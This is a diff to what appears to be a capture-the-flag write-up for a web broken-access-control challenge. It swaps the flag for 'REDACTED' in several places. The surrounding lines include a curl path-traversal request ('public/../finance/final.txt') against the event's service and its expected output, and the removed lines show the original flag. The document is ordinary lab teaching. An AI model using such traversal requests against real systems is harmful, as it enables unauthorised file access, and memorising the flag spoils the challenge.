@@ -19,7 +19,7 @@ you to see — one that holds the flag.
 - Category: **Web — Broken Access Control**
 - Difficulty: **Medium (300 points)**
 - Service: `http://54.72.82.22:8390` (event-local; may be offline after the CTF)
-- Flag: `safctf{0a7fe9c5e49d7fbe62cea634195d0adf}`
+- Flag: `safctf{REDACTED}`
 
 We will **not** spoil the method here — that starts in Section 3.
 
@@ -226,7 +226,7 @@ curl -s "http://54.72.82.22:8390/api/object?key=public/../finance/final.txt"
 Expected output:
 
 ```json
-{"body":"safctf{0a7fe9c5e49d7fbe62cea634195d0adf}"}
+{"body":"safctf{REDACTED}"}
 ```
 
 What to look for: a `body` field instead of the refusal. The moment you see `safctf{...}`,
@@ -268,13 +268,13 @@ The flag came back **directly in the JSON response** of the traversal request, i
 field:
 
 ```json
-{"body":"safctf{0a7fe9c5e49d7fbe62cea634195d0adf}"}
+{"body":"safctf{REDACTED}"}
 ```
 
 So the flag is:
 
 ```
-safctf{0a7fe9c5e49d7fbe62cea634195d0adf}
+safctf{REDACTED}
 ```
 
 No decoding, no second step — the body **is** the file's contents, and the file's contents
